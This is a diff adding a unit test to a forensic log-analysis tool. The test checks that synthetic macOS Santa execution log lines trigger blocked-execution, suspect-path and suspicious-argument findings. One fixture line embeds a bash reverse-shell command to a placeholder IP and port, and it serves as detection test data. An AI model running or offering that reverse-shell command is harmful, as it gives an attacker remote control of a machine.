@@ -213,6 +213,20 @@ class Linux(_td.Documents):
         self.assertIn("mallory", ch["title"])
         self.assertEqual([t for t in rep["timeline"] if t["kind"].startswith("linux.package")], [])   # local times are not put on the UTC timeline
 
+    def test_macos_santa_log(self):
+        h = "d" * 64
+        log = (f"[2026-04-01T10:00:00.000Z] I santad: action=EXEC|decision=ALLOW|reason=CERT|sha256={h}|pid=10|ppid=1|uid=501|user=eve|gid=20|group=staff|mode=M|path=/bin/bash|args=bash -i >& /dev/tcp/203.0.113.9/4444 0>&1\n"
+               f"[2026-04-01T10:00:05.000Z] I santad: action=EXEC|decision=DENY|reason=BINARY|sha256={h}|pid=11|ppid=10|uid=501|user=eve|gid=20|group=staff|mode=L|path=/Users/Shared/.x/run\n").encode()
+        ts, rep = self._go(log)
+        self.assertEqual(ts["e0.classify"]["result"]["result"]["output"]["evidence_type"], "macos_santa_log")
+        self.assertEqual(ts["e0.authlog"]["state"], "completed")
+        rules = sorted(f["rule"] for f in rep["findings"] if f["rule"])
+        self.assertEqual(rules, ["santa_exec_blocked", "santa_exec_suspect_path", "santa_suspicious_arguments"])
+        self.assertTrue(all(f["explanation"]["catalogued"] for f in rep["findings"] if f["rule"]))
+        rev = next(f for f in rep["findings"] if f["rule"] == "santa_suspicious_arguments")
+        self.assertEqual((rev["severity"], rev["basis"][0]["locator"]), ("high", "line 1"))
+        self.assertEqual(sorted(t["when_utc"][:19] for t in rep["timeline"] if t["kind"] == "macos.santa_exec"), ["2026-04-01T10:00:00", "2026-04-01T10:00:05"])
+
     def test_network_connections_snapshot(self):
         import json
 
